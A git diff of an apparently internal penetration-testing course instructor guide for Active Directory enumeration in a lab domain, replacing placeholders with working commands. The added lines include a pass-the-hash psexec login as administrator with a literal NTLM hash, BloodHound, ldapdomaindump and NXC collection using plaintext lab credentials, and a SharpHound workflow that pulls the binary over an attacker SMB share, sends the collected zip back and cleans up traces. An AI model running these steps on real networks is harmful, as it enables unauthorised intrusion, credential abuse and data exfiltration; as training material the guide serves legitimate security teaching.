@@ -2,14 +2,19 @@
 id: M07-INSTRUCTOR
 title: M07 Instructor Guide
 type: instructor-guide
-status: in-review
-version: "0.9.0"
+status: validated
+version: "1.0.0"
 owner: TCOD
 audience: [cadre]
 export: exclude
-last_reviewed: 2026-08-05
+last_reviewed: 2026-08-29
 tags: [active-directory, post-compromise, enumeration, instructor-guide, lab-03]
 module: M07
+reviewers:
+  - technical-reviewer
+  - instructional-reviewer
+approved_by: TCOD
+release_date: 2026-08-29
 ---
 
 # M07 Instructor Guide
@@ -19,8 +24,6 @@ module: M07
 Deliver M07 as a practical decision-and-evidence module. Students are moving from M06 initial access into the first systematic look at the environment. The instructor must keep the room focused on facts, relationships, limitations, and handoff quality rather than attack execution.
 
 Students normally work individually. They begin with a low-privileged domain credential produced by M06 or provided by the instructor as an approved fallback. A Windows shell may be available from M06; if not, provide a controlled shell demonstration or sanitized fallback output for the host-enumeration segment. Default host examples should use `heisenberg` unless the active instructor pack selects a different workstation.
-
-The guide intentionally preserves placeholders where the source notes used placeholders. Do not populate placeholders in this repository copy. Resolved command packs and exact classroom credentials belong only to the controlled delivery pack for the active LAB-03 build.
 
 ## Instructor Preparation
 
@@ -74,16 +77,16 @@ Before SharpHound demonstration:
 
 ## Delivery Plan
 
-| Segment | Time | Mode | Instructor action | Student action | Evidence |
-|---|---:|---|---|---|---|
-| Opening and M06 handoff | 10 min | Guided | Confirm starting state, scope, artifact path, and M08 boundary | Record handoff context without secrets | Handoff line in evidence record |
-| Enumeration model | 20 min | Concept | Teach enumeration as a repeated cycle; draw host/domain split | Answer checks and map current context | None or quick notes |
-| Host enumeration | 35 min | Practical | Demonstrate first commands; monitor shell/fallback path | Run or interpret host enumeration | Current user/host/domain/local context |
-| Domain enumeration with NXC/Impacket | 35 min | Practical + demo | Lead NXC core; show selected Impacket comparison | Run NXC core; optionally observe/try Impacket | Domain summary and output refs |
-| ldapdomaindump | 20 min | Practical | Show output directory and major file families | Run placeholder workflow or use fallback | LDAP artifact path and one observation |
-| BloodHound CE and collectors | 35 min | Demo + practical | Show setup concept, start path, student collector, import, NXC/SharpHound alternatives | Start CE, collect/import data, identify node and relationship | Import confirmation, archive path, finding |
-| Evidence and M08 handoff | 15 min | Review | Review evidence records and boundary | Complete evidence and handoff note | Evidence record and M08 question |
-| Buffer/compression | 10 min | Flexible | Resolve failures or compress optional material | Use fallback and record limitation | Limitation note |
+| Segment                              |   Time | Mode             | Instructor action                                                                      | Student action                                                | Evidence                                   |
+| ------------------------------------ | -----: | ---------------- | -------------------------------------------------------------------------------------- | ------------------------------------------------------------- | ------------------------------------------ |
+| Opening and M06 handoff              | 10 min | Guided           | Confirm starting state, scope, artifact path, and M08 boundary                         | Record handoff context without secrets                        | Handoff line in evidence record            |
+| Enumeration model                    | 20 min | Concept          | Teach enumeration as a repeated cycle; draw host/domain split                          | Answer checks and map current context                         | None or quick notes                        |
+| Host enumeration                     | 35 min | Practical        | Demonstrate first commands; monitor shell/fallback path                                | Run or interpret host enumeration                             | Current user/host/domain/local context     |
+| Domain enumeration with NXC/Impacket | 35 min | Practical + demo | Lead NXC core; show selected Impacket comparison                                       | Run NXC core; optionally observe/try Impacket                 | Domain summary and output refs             |
+| ldapdomaindump                       | 20 min | Practical        | Show output directory and major file families                                          | Run workflow or use fallback                                  | LDAP artifact path and one observation     |
+| BloodHound CE and collectors         | 35 min | Demo + practical | Show setup concept, start path, student collector, import, NXC/SharpHound alternatives | Start CE, collect/import data, identify node and relationship | Import confirmation, archive path, finding |
+| Evidence and M08 handoff             | 15 min | Review           | Review evidence records and boundary                                                   | Complete evidence and handoff note                            | Evidence record and M08 question           |
+| Buffer/compression                   | 10 min | Flexible         | Resolve failures or compress optional material                                         | Use fallback and record limitation                            | Limitation note                            |
 
 ## Segment 1 — Opening and M06 Handoff
 
@@ -143,74 +146,147 @@ Ask:
 
 Use live shell when available. If not, demonstrate from the instructor host or provide fallback output. Keep this block read-only.
 
+Live shell via psexec:
+```bash
+impacket-psexec administrator@10.10.10.20 -hashes aad3b435b51404eeaad3b435b51404ee:7facdc498ed1680c4fd1448319a8c04f
+```
+
 ### Student-run general commands
+#### Identity and domain context
 
 ```cmd
+# Shows the current user context.
 whoami
+
+# Shows current user context plus groups, privileges, and security identifiers.
 whoami /all
+
+# Shows the computer hostname.
 hostname
+
+# Shows the Windows domain or workgroup for the current user.
 echo %USERDOMAIN%
+
+# Shows the current username.
 echo %USERNAME%
-echo %LOGONSERVER%
+
+# Shows the local computer name.
 echo %COMPUTERNAME%
 ```
 
+#### System and network context
+
 ```cmd
+# Shows detailed system information, including OS version, patches, uptime, domain/workgroup, and hardware summary.
 systeminfo
+
+# Shows detailed network adapter configuration, including IP addresses, DNS servers, DHCP status, and MAC addresses.
 ipconfig /all
+
+# Shows the local routing table.
 route print
+
+# Shows the ARP cache, mapping nearby IP addresses to MAC addresses.
 arp -a
+
+# Shows active network connections and listening ports with process IDs.
 netstat -ano
 ```
 
+#### Local accounts, groups, shares, and mapped drives
+
 ```cmd
+# Lists local user accounts.
 net user
+
+# Lists local groups.
 net localgroup
+
+# Lists members of the local Administrators group.
 net localgroup administrators
+
+# Lists shared folders and administrative shares on the local computer.
 net share
+
+# Shows mapped network drives and active network connections.
 net use
 ```
 
+#### Services, processes, and scheduled tasks
+
 ```cmd
+# Lists running processes.
 tasklist
+
+# Lists running processes and the services hosted inside each process.
 tasklist /svc
+
+# Lists active services.
 sc query
+
+# Lists all services, including stopped services.
 sc query state= all
+
+# Lists services with name, display name, state, startup mode, service account, and executable path.
 wmic service get name,displayname,state,startmode,startname,pathname
 ```
 
 ```cmd
+# Shows scheduled tasks in detailed list format.
 schtasks /query /fo LIST /v
 ```
 
+#### File-system context
+
 ```cmd
+# Lists the contents of the root of the C: drive.
 dir C:\
+
+# Lists user profile directories.
 dir C:\Users
+
+# Lists contents of the Public user profile.
 dir C:\Users\Public
+
+# Lists contents of the ProgramData directory, commonly used for application-wide data.
 dir C:\ProgramData
 ```
 
 ### PowerShell equivalents when available
 
 ```powershell
+# Shows the Windows domain or workgroup for the current user.
 $env:USERDOMAIN
+
+# Shows the current username.
 $env:USERNAME
+
+# Shows the logon server used for the current session.
 $env:LOGONSERVER
+
+# Lists local user accounts.
 Get-LocalUser
+
+# Lists local groups.
 Get-LocalGroup
+
+# Lists members of the local Administrators group.
 Get-LocalGroupMember Administrators
+
+# Lists running processes.
 Get-Process
+
+# Lists services and their status.
 Get-Service
+
+# Lists scheduled tasks.
 Get-ScheduledTask
+
+# Shows IP configuration for network adapters.
 Get-NetIPConfiguration
+
+# Shows current TCP connections and listening ports.
 Get-NetTCPConnection
-```
-
-### Instructor demonstration only
-
-```cmd
-query user
-qwinsta
 ```
 
 Frame sessions/logged-on users as dynamic and potentially sensitive. Students interpret what the output category means; they do not treat it as permission for lateral movement.
@@ -322,10 +398,10 @@ Require students to answer:
 
 ### Student workflow
 
-Preserve the source placeholder:
+Command to run collection:
 
 ```text
-<PLACEHOLDER - CODE to RUN ldapdomain dump>
+ldapdomaindump 10.10.10.10 -u 'lospollos.local\w.white' -p Password1
 ```
 
 Useful options to explain:
@@ -387,22 +463,139 @@ If BloodHound reports first-run state, students stop and ask. The instructor eit
 
 ### Student collector — bloodhound-ce-python
 
-Students run the approved placeholder workflow:
+> [!warning] Collector compatibility
+> `bloodhound-python` is the older/legacy BloodHound.py ingestor style. `bloodhound-ce-python` is the Python ingestor intended for BloodHound CE-compatible output.
+>
+> [!info]
+> `bloodhound-python` → legacy BloodHound / older JSON format
+>
+> [!info]
+> `bloodhound-ce-python` → BloodHound Community Edition / CE-compatible format
+
+Students run the approved workflow:
 
 ```text
-<PLACEHOLDER - BH-CE-PY CODE HERE>
+bloodhound-ce-python -u w.white -p Password1 -d  lospollos.local -ns 10.10.10.10 -c all
 ```
 
-Expected output placeholder:
+Expected output:
 
 ```text
-<PLACEHOLDER - BH-CE-PY OUTPUT>
+INFO: BloodHound.py for BloodHound Community Edition
+INFO: Found AD domain: lospollos.local
+INFO: Getting TGT for user
+WARNING: Failed to get Kerberos TGT. Falling back to NTLM authentication. Error: [Errno Connection error (hermanos-dc.lospollos.local:88)] [Errno -2] Name or service not known
+INFO: Connecting to LDAP server: hermanos-dc.lospollos.local
+INFO: Found 1 domains
+INFO: Found 1 domains in the forest
+INFO: Found 4 computers
+INFO: Connecting to LDAP server: hermanos-dc.lospollos.local
+INFO: Found 10 users
+INFO: Found 52 groups
+INFO: Found 3 gpos
+INFO: Found 3 ous
+INFO: Found 19 containers
+INFO: Found 0 trusts
+INFO: Starting computer enumeration with 10 workers
+INFO: Querying computer: lab-printer.lospollos.local
+INFO: Querying computer: capncook.lospollos.local
+INFO: Querying computer: heisenberg.lospollos.local
+INFO: Querying computer: hermanos-dc.lospollos.local
+INFO: Done in 00M 14S
+```
+
+```text
+<timestamp-YYYYMMDDHHMMSS>_computers.json
+<timestamp-YYYYMMDDHHMMSS>_domains.json
+<timestamp-YYYYMMDDHHMMSS>_groups.json
+<timestamp-YYYYMMDDHHMMSS>_users.json
+<timestamp-YYYYMMDDHHMMSS>_containers.json
+<timestamp-YYYYMMDDHHMMSS>_gpos.json
+<timestamp-YYYYMMDDHHMMSS>_ous.json
 ```
 
 Require the output archive or JSON path to be recorded under:
 
 ```text
 ~/labs/play-ground/m07/bloodhound/
+```
+
+The `-ns 10.10.10.10` option tells `bloodhound-ce-python` to use the lab DNS server as the nameserver. This allows domain names such as `hermanos-dc.lospollos.local` to resolve correctly during collection.
+
+Alternatively, students can provide the domain controller directly using `-dc` and the domain controller hostname. However, for hostname-based `-dc` usage to work reliably, the local `/etc/hosts` file must be edited so the domain controller hostname resolves correctly.
+
+Example `/etc/hosts` entry:
+
+```
+10.10.10.10 hermanos-dc.lospollos.local hermanos-dc
+```
+
+#### Update `/etc/hosts` for lab name resolution
+
+If students use hostname-based options such as `-dc hermanos-dc.lospollos.local`, they must ensure the lab hostnames resolve locally.
+
+Edit `/etc/hosts`:
+
+```bash
+sudo nano /etc/hosts
+```
+
+Add the following lab entries:
+
+```text
+10.10.10.10 hermanos-dc.lospollos.local hermanos-dc
+10.10.10.20 heisenberg.lospollos.local heisenberg
+10.10.10.30 capncook.lospollos.local capncook
+10.10.10.50 los-printer.lospollos.local los-printer
+172.16.0.1 m11-pivot-target
+172.16.0.13 hermanos-dc-internal
+```
+
+Save the file, then verify resolution:
+
+```bash
+getent hosts hermanos-dc.lospollos.local
+getent hosts heisenberg.lospollos.local
+getent hosts capncook.lospollos.local
+getent hosts los-printer.lospollos.local
+getent hosts m11-pivot-target
+```
+
+#### Add lab hosts using `echo` and `tee`
+
+Students can append the required lab host entries with `echo` and `tee`:
+
+```bash
+echo "10.10.10.10 hermanos-dc.lospollos.local hermanos-dc" | sudo tee -a /etc/hosts
+echo "10.10.10.20 heisenberg.lospollos.local heisenberg" | sudo tee -a /etc/hosts
+echo "10.10.10.30 capncook.lospollos.local capncook" | sudo tee -a /etc/hosts
+echo "10.10.10.50 los-printer.lospollos.local los-printer lab-printer.lospollos.local lab-printer" | sudo tee -a /etc/hosts
+echo "172.16.0.1 m11-pivot-target" | sudo tee -a /etc/hosts
+echo "172.16.0.13 hermanos-dc-internal" | sudo tee -a /etc/hosts
+```
+
+Alternatively, add all entries in one command:
+
+```bash
+cat <<'EOF' | sudo tee -a /etc/hosts
+10.10.10.10 hermanos-dc.lospollos.local hermanos-dc
+10.10.10.20 heisenberg.lospollos.local heisenberg
+10.10.10.30 capncook.lospollos.local capncook
+10.10.10.50 los-printer.lospollos.local los-printer lab-printer.lospollos.local lab-printer
+172.16.0.1 m11-pivot-target
+172.16.0.13 hermanos-dc-internal
+EOF
+```
+
+Verify the entries:
+
+```bash
+getent hosts hermanos-dc.lospollos.local
+getent hosts heisenberg.lospollos.local
+getent hosts capncook.lospollos.local
+getent hosts los-printer.lospollos.local
+getent hosts lab-printer.lospollos.local
+getent hosts m11-pivot-target
 ```
 
 ### Upload and bounded analysis
@@ -425,27 +618,82 @@ Students must not execute the path.
 ### Instructor demo — NXC BloodHound collector
 
 ```text
-<PLACEHOLDER - NXC BH COLLECTOR CODE>
+nxc ldap 10.10.10.10 -u w.white -p Password1 --bloodhound -c all --dns-server 10.10.10.10
 ```
 
 ```text
-<PLACEHOLDER - NXC BH OUTPUT>
+LDAP        10.10.10.10     389    HERMANOS-DC      [*] Windows Server 2022 Build 20348 (name:HERMANOS-DC) (domain:lospollos.local) (signing:None) (channel binding:Never)
+LDAP        10.10.10.10     389    HERMANOS-DC      [+] lospollos.local\w.white:Password1
+LDAP        10.10.10.10     389    HERMANOS-DC      Resolved collection methods: acl, group, session, objectprops, psremote, container, trusts, rdp, dcom, localadmin
+LDAP        10.10.10.10     389    HERMANOS-DC      Done in 0M 14S
+LDAP        10.10.10.10     389    HERMANOS-DC      Compressing output into /home/kali/.nxc/logs/HERMANOS-DC_10.10.10.10_2026-08-29_003531_bloodhound.zip
 ```
 
 Explain that NXC collection is convenient when the workflow is already using NXC for LDAP/SMB enumeration. Students do not need to duplicate this method because they already collect data with bloodhound-ce-python.
 
 ### Instructor demo — SharpHound CE
 
-```text
-<PLACEHOLDER - CREATE FOLDER ON KALI, USE IMPACKET-SMBERVER, PREPARE SHARPHOUND BINARY>
-```
+Navigate to `SharpHound.exe` location on attacker machine, then:
 
 ```text
-<PLACEHOLDER - PSEXEC SHELL, MOUNT SHARE, DOWNLOAD BINARY, EXECUTE, MOV ZIP TO SHARE, CLEANUP>
+sudo impacket-smbserver share . -smb2support -username user -password pass
 ```
 
-```text
-<PLACEHOLDER - ON KALI UNZIP, SHOW ..>
+In another terminal :
+```bash
+impacket-psexec administrator@10.10.10.20 -hashes aad3b435b51404eeaad3b435b51404ee:7facdc498ed1680c4fd1448319a8c04f
+```
+
+In PsExec context:
+
+```powershell
+# cd to writable directory
+C:\Windows\system32> cd c:\Users\Public\Downloads
+
+# mount SMB share
+c:\Users\Public\Downloads> net use Z: \\10.10.10.1\share /user:user pass
+
+# copy SharpHound.exe
+c:\Users\Public\Downloads> copy z:\SharpHound.exe c:\Users\Public\Downloads\SharpHound.exe
+
+# execute SharpHound.exe and wait until collection is finished
+c:\Users\Public\Downloads> ./SharpHound.exe
+
+# check content of directory
+c:\Users\Public\Downloads> dir
+
+# move collected zip file to SMB share on attacker machine
+c:\Users\Public\Downloads> move 20260828214421_BloodHound.zip Z:\20260828214421_BloodHound.zip
+
+# cleaup on victim machine
+del SharpHound.exe
+del /q *.bin
+
+# unmount share
+net use Z: /delete
+
+# if the drive is in use, force it
+net use Z: /delete /y
+```
+
+Back on kali, kill `impacket-smbserver` and extract zip file:
+
+```bash
+unzip 20260828214421_BloodHound.zip
+Archive:  20260828214421_BloodHound.zip
+  inflating: 20260828214421_computers.json
+  inflating: 20260828214421_users.json
+  inflating: 20260828214421_groups.json
+  inflating: 20260828214421_containers.json
+  inflating: 20260828214421_domains.json
+  inflating: 20260828214421_gpos.json
+  inflating: 20260828214421_ous.json
+  inflating: 20260828214421_rootcas.json
+  inflating: 20260828214421_aiacas.json
+  inflating: 20260828214421_enterprisecas.json
+  inflating: 20260828214421_ntauthstores.json
+  inflating: 20260828214421_certtemplates.json
+  inflating: 20260828214421_issuancepolicies.json
 ```
 
 Frame SharpHound as useful when collection is better from a Windows domain-joined host or jump box. Tie this demo back to M02 file transfer through SMB. If AV/EDR blocks it, stop and discuss detection/control implications. Do not bypass.
